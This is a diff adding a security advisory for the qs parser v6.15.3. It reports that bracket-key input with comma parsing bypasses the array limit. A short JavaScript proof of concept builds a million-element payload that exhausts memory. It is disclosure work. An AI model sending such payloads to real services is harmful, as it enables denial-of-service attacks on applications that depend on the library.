@@ -1,0 +1,35 @@
+qs array-limit bypass via bracket-key comma parsing
+
+### Summary
+
+`qs` `v6.15.3` allows bracket-key input to bypass `arrayLimit` and `throwOnLimitExceeded` when `comma: true`. The input `a[]=1,2,3,4` succeeds with `arrayLimit: 3`, while the equivalent plain-key input is rejected.
+
+Affected version tested:
+
+```text
+qs v6.15.3
+commit 18d085e919dae70c8f1b200ab99323058edab2c2
+```
+
+### Details
+
+`parseArrayValue()` enforces the comma limit only for flat values. The `a[]` form is marked non-flat, so its comma-separated value is wrapped after parsing and the inner array is not checked. A single parameter can therefore materialize arbitrarily large arrays.
+
+### PoC
+
+```js
+const qs = require('qs')
+const options = { comma: true, arrayLimit: 3, throwOnLimitExceeded: true }
+
+const result = qs.parse('a[]=1,2,3,4', options)
+console.log(result.a[0].length) // 4; expected RangeError
+
+const big = qs.parse('a[]=' + '1,'.repeat(1000000) + '1', { comma: true, arrayLimit: 20 })
+console.log(big.a[0].length) // 1000001
+```
+
+On `v6.15.3`, the first input parses successfully and the second creates an array with 1,000,001 elements. The equivalent `a=1,2,3,4` input throws `RangeError` as expected.
+
+### Impact
+
+An attacker who can supply a query string or form body can bypass configured array limits and force excessive memory allocation, causing denial of service. The limit must be applied after comma splitting and before the resulting array is wrapped.
